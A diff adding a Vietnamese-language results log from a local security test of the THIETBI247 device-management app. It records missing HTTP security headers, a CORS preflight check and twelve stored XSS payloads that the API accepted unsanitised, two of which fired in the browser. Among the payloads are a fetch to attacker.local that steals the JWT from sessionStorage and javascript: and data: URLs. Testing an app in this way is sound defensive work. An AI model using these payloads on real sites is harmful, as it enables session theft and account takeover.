@@ -1,0 +1,72 @@
+================================================================================
+[BEFORE] KẾT QUẢ THỰC NGHIỆM 12 PAYLOAD XSS, HEADERS & CORS TRÊN THIETBI247
+Thời gian chạy: 2026-12-18T13:08:30.744Z
+Backend API   : http://localhost:8081/thietbi247/api
+Frontend UI   : http://localhost:5173
+================================================================================
+
+--- [1] KIỂM TRA HTTP SECURITY HEADERS (GET /api/admin/device -> HTTP 200) ---
+  content-security-policy: (MISSING - KHÔNG CÓ)
+  x-frame-options: DENY
+  x-content-type-options: nosniff
+  referrer-policy: (MISSING - KHÔNG CÓ)
+  permissions-policy: (MISSING - KHÔNG CÓ)
+  cross-origin-resource-policy: (MISSING - KHÔNG CÓ)
+  cache-control: no-cache, no-store, max-age=0, must-revalidate
+
+--- [2] KIỂM TRA CHÍNH SÁCH CORS PREFLIGHT ---
+  Header lạ (X-Custom-Attacker-Header) : HTTP 200 | Allow-Headers: X-Custom-Attacker-Header
+  Origin lạ (https://evil-attacker...) : HTTP 403 | Allow-Origin : (blocked)
+
+--- [3] ĐĂNG NHẬP TÀI KHOẢN QUẢN TRỊ (admin) ---
+  POST /api/auth/token -> HTTP 200 (JWT cấp thành công, độ dài 311 ký tự)
+
+--- [4] KIỂM TRA URL ĐỘC HẠI TRONG TRƯỜNG HÌNH ẢNH THIẾT BỊ (XSS-10, XSS-11, XSS-12) ---
+  [XSS-10] Input image="JaVa\tScRiPt:alert('XSS_10_BYPASS')"
+           -> HTTP 201 | Stored productName="MacBook Pro M3 <img src=x onerror=alert('XSS_DEV')>" | Stored image="JaVa	ScRiPt:alert('XSS_10_BYPASS')" | Stored desc="Laptop đồ họa <script>alert('XSS_DESC')</script> hiệu năng cao"
+  [XSS-11] Input image="data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTXzExX0RBVEEnKTwvc2NyaXB0Pg=="
+           -> HTTP 201 | Stored productName="Camera Hội nghị Logitech Rally" | Stored image="data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTXzExX0RBVEEnKTwvc2NyaXB0Pg==" | Stored desc="Camera phòng họp trực tuyến 4K"
+  [XSS-12-URL] Input image="//evil.attacker.local/xss.svg"
+           -> HTTP 201 | Stored productName="Bộ chuyển đổi HDMI Không dây" | Stored image="//evil.attacker.local/xss.svg" | Stored desc="Thiết bị trình chiếu không dây"
+
+--- [5] MA TRẬN KẾT QUẢ THỬ NGHIỆM PAYLOAD XSS TRÊN BÁO CÁO LỖI & THÔNG BÁO ---
+  [XSS-01] Thẻ <script> thuần (Pure Script Tag)
+           Payload gửi : <script>alert('XSS_01_SCRIPT')</script>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <script>alert('XSS_01_SCRIPT')</script>
+  [XSS-03] Sự kiện <img src=x onerror=...> tự kích hoạt
+           Payload gửi : <img src=x onerror="alert('XSS_03_IMG_ONERROR')">
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <img src=x onerror="alert('XSS_03_IMG_ONERROR')">
+  [XSS-04] Sự kiện đồ họa <svg/onload=...>
+           Payload gửi : <svg/onload="alert('XSS_04_SVG_ONLOAD')">
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <svg/onload="alert('XSS_04_SVG_ONLOAD')">
+  [XSS-06] Khung nhúng <iframe srcdoc="<script>...">
+           Payload gửi : <iframe srcdoc="<script>alert('XSS_06_IFRAME_SRCDOC')</script>"></iframe>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <iframe srcdoc="<script>alert('XSS_06_IFRAME_SRCDOC')</script>"></iframe>
+  [XSS-09] Liên kết Markdown [text](javascript:...) trong ChatBot
+           Payload gửi : [Bấm vào đây để sửa lỗi](javascript:alert(sessionStorage.getItem('accessToken')))
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: [Bấm vào đây để sửa lỗi](javascript:alert(sessionStorage.getItem('accessToken')))
+  [XSS-07] Thuộc tính sự kiện chuột <a onmouseover=...>
+           Payload gửi : <a href="https://thietbi247.vn" onmouseover="alert('XSS_07_MOUSEOVER')">Di chuột xem mô tả lỗi</a>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <a href="https://thietbi247.vn" onmouseover="alert('XSS_07_MOUSEOVER')">Di chuột xem mô tả lỗi</a>
+  [XSS-02] Văn bản tiếng Việt trộn <script> (Stored Script)
+           Payload gửi : Màn hình bị nhấp nháy <script>alert('XSS_02_STORED')</script>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Màn hình bị nhấp nháy <script>alert('XSS_02_STORED')</script>
+  [XSS-05] Thẻ HTML5 <details open ontoggle=...> tự chạy
+           Payload gửi : <details open ontoggle="alert('XSS_05_DETAILS_ONTOGGLE')">Chi tiết lỗi nguồn</details>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <details open ontoggle="alert('XSS_05_DETAILS_ONTOGGLE')">Chi tiết lỗi nguồn</details>
+  [XSS-08] Đánh cắp JWT trong sessionStorage qua <img onerror>
+           Payload gửi : Lỗi cổng sạc <img src=x onerror="fetch('http://attacker.local/steal?jwt='+sessionStorage.getItem('accessToken'))">
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: Lỗi cổng sạc <img src=x onerror="fetch('http://attacker.local/steal?jwt='+sessionStorage.getItem('accessToken'))">
+  [XSS-12] Thẻ <body onload=...> & URL tương đối giao thức //evil
+           Payload gửi : <body onload="alert('XSS_12_BODY')">Thiết bị hỏng cáp HDMI</body>
+           Kết quả API : HTTP 201 -> Dữ liệu lưu DB: <body onload="alert('XSS_12_BODY')">Thiết bị hỏng cáp HDMI</body>
+
+--- [6] DỮ LIỆU THÔNG BÁO TRẢ VỀ TỪ GET /api/admin/notification/myinfo ---
+  - Notification: "Phê duyệt báo lỗi: APPROVED"
+  - Notification: "Phê duyệt mượn thiết bị: APPROVED"
+  - Notification: "Phê duyệt báo lỗi: APPROVED"
+  - Notification: "Phê duyệt mượn thiết bị: APPROVED"
+
+--- [7] KIỂM TRA TRÌNH DUYỆT THỰC TẾ TRÊN CHATBOT WIDGET (http://localhost:5173/) ---
+  Số lần JavaScript XSS tự động kích hoạt (window.__xssAlerts.length): 2
+  Danh sách alert XSS đã nổ trên trình duyệt: ["XSS_05_DETAILS_ONTOGGLE","XSS_03_IMG_ONERROR"]
